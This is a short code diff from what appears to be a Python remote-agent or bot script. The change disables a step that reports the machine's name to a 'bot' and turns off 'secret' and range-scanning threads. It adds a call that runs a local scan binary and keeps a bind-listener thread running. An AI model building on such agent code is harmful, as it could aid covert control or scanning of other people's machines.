@@ -9,34 +9,33 @@ from exec  import uname_n
 
 from recv import agent_bind
 
-
+import os
 
 
 def main() :
    
 
- machine_name = uname_n()
- msg_to_bot = f'agent {machine_name} get_ip  now ...' 
- bot_secret(msg_to_bot)
+# machine_name = uname_n()
+
 
  agent_bin_func   = threading.Thread(target=agent_bind)
  agent_bin_func.start()
 
-
+ os.system('../teste/scan')
 
 
  while True:
   
   
 
-  secret_func  = threading.Thread(target=secret, daemon=True)
-  secret_func.start()
+ # secret_func  = threading.Thread(target=secret, daemon=True)
+  #secret_func.start()
 
  # cron_func = threading.Thread(target=cron , daemon=True)
 #  cron_func.start()
 
-  get_range_func = threading.Thread(target=get_range , daemon=True)
-  get_range_func.start()
+  #get_range_func = threading.Thread(target=get_range , daemon=True)
+  #get_range_func.start()
 
 
  
